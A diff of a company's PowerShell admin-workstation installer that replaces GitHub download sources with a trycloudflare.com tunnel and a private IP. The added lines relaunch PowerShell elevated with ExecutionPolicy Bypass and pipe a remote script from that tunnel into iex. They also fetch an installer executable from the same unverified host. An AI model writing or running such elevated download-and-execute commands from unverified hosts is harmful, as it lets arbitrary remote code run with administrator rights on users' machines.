@@ -1,4 +1,4 @@
-﻿# =========================================================================
+# =========================================================================
 # Shree Vasu Logistics Limited - Admin Workstation Automated Installer
 # Target: SVLL IT Support Workstation (Admin Edition v1.1)
 # Developed by: Kunal Turkar
@@ -16,7 +16,7 @@ $ErrorActionPreference = "Stop"
 $isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
 if (-not $isAdmin) {
     Write-Host "[!] Elevation required. Requesting Administrator permissions..." -ForegroundColor Yellow
-    $cliArgs = "-NoProfile -ExecutionPolicy Bypass -Command `"& { [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12; irm https://raw.githubusercontent.com/kunal-dev-stack/svll-it-workstation/main/install-admin.ps1 | iex }`""
+    $cliArgs = "-NoProfile -ExecutionPolicy Bypass -Command `"& { [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12; irm https://authority-encourage-def-prints.trycloudflare.com/install-admin.ps1 | iex }`""
     Start-Process powershell.exe -ArgumentList $cliArgs -Verb RunAs
     exit 0
 }
@@ -75,10 +75,8 @@ Start-Sleep -Seconds 1
 $downloadCandidates = @(
     "$ServerUrl/download/admin-setup",
     "$ServerUrl/api/agent/admin-setup",
-    "https://github.com/kunal-dev-stack/svll-it-workstation/releases/download/v1.1/SVLL-IT-Workstation-Admin-v1.1-Setup.exe",
-    "https://github.com/kunal-dev-stack/svll-it-workstation/releases/download/v1.1/SVLL-IT-Workstation-Admin-Setup.exe",
-    "https://github.com/kunal-dev-stack/svll-it-workstation/releases/latest/download/SVLL-IT-Workstation-Admin-v1.1-Setup.exe",
-    "https://github.com/kunal-dev-stack/svll-it-workstation/releases/latest/download/SVLL-IT-Workstation-Admin-Setup.exe"
+    "https://authority-encourage-def-prints.trycloudflare.com/download/admin-setup",
+    "http://192.168.10.222:5000/download/admin-setup"
 )
 $tempExe = Join-Path $env:TEMP "SVLL-IT-Workstation-Admin-v1.1-Setup.exe"
 
